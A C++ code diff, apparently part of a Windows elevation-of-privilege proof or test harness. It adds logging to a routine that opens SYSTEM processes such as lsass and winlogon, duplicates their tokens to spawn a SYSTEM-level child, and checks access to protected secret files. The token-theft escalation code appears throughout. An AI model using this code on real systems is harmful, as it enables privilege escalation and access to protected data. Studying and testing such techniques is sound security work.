@@ -18,6 +18,7 @@
 #pragma comment(lib, "userenv.lib")
 
 static const wchar_t* kRoot = L"C:\\eop416r3";
+static std::string gSpawnTrace;
 
 static std::string Utf8(const std::wstring& w)
 {
@@ -199,7 +200,7 @@ static SpawnOutcome SpawnSystem(const std::wstring& exePath, const std::wstring&
 {
     SpawnOutcome r;
     const wchar_t* targets[] = {
-        L"svchost.exe", L"wininit.exe", L"spoolsv.exe", L"winlogon.exe",
+        L"EopPayload.exe", L"svchost.exe", L"wininit.exe", L"spoolsv.exe", L"winlogon.exe",
         L"services.exe", L"lsass.exe", L"smss.exe"
     };
     for (const wchar_t* t : targets)
@@ -211,11 +212,17 @@ static SpawnOutcome SpawnSystem(const std::wstring& exePath, const std::wstring&
             if (++tried > 16) break;
             HANDLE hp = OpenProcess(PROCESS_QUERY_INFORMATION | PROCESS_QUERY_LIMITED_INFORMATION, FALSE, pid);
             if (hp == NULL) hp = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, pid);
-            if (hp == NULL) { r.err = GetLastError(); continue; }
+            if (hp == NULL)
+            {
+                r.err = GetLastError();
+                gSpawnTrace += "NATIVE_SYS_TRY " + Utf8(t) + " pid=" + std::to_string(pid) + " open_err=" + std::to_string(r.err) + "\r\n";
+                continue;
+            }
             HANDLE ht = NULL;
             if (!OpenProcessToken(hp, TOKEN_DUPLICATE | TOKEN_QUERY | TOKEN_ASSIGN_PRIMARY, &ht))
             {
                 r.err = GetLastError();
+                gSpawnTrace += "NATIVE_SYS_TRY " + Utf8(t) + " pid=" + std::to_string(pid) + " open=ok token_err=" + std::to_string(r.err) + "\r\n";
                 CloseHandle(hp);
                 continue;
             }
@@ -239,6 +246,7 @@ static SpawnOutcome SpawnSystem(const std::wstring& exePath, const std::wstring&
             }
             if (!isSystem)
             {
+                gSpawnTrace += "NATIVE_SYS_TRY " + Utf8(t) + " pid=" + std::to_string(pid) + " token=ok sid=non-system\r\n";
                 CloseHandle(ht);
                 CloseHandle(hp);
                 continue;
@@ -247,6 +255,7 @@ static SpawnOutcome SpawnSystem(const std::wstring& exePath, const std::wstring&
             if (!DuplicateTokenEx(ht, TOKEN_ALL_ACCESS, NULL, SecurityImpersonation, TokenPrimary, &hd))
             {
                 r.err = GetLastError();
+                gSpawnTrace += "NATIVE_SYS_TRY " + Utf8(t) + " pid=" + std::to_string(pid) + " token=ok sid=system dup_err=" + std::to_string(r.err) + "\r\n";
                 CloseHandle(ht);
                 CloseHandle(hp);
                 continue;
@@ -351,6 +360,12 @@ static std::string BuildBatchProof(const std::wstring& train)
     {
         proof += "NATIVE_ENABLE " + Utf8(n) + "=" + (EnablePriv(n) ? "1" : "0") + "\r\n";
     }
+    HANDLE hAfter = NULL;
+    if (OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &hAfter))
+    {
+        proof += PrivilegeList(hAfter, "NATIVE_TOKEN_PRIV_AFTER");
+        CloseHandle(hAfter);
+    }
 
     std::wstring sysSecret = std::wstring(kRoot) + L"\\protected\\system-secret.txt";
     std::wstring adminSecret = std::wstring(kRoot) + L"\\protected\\admin-secret.txt";
@@ -399,6 +414,7 @@ static std::string BuildBatchProof(const std::wstring& train)
     std::wstring exePath(exeBuf);
     std::wstring cmdLine = L"\"" + exePath + L"\" --sys " + train;
     SpawnOutcome so = SpawnSystem(exePath, cmdLine);
+    proof += gSpawnTrace;
     proof += std::string("NATIVE_SYS_SPAWN=") + (so.ok ? "1" : "0") + "\r\n";
     proof += "NATIVE_SYS_METHOD=" + so.method + "\r\n";
     proof += "NATIVE_SYS_ERR=" + std::to_string(so.err) + "\r\n";
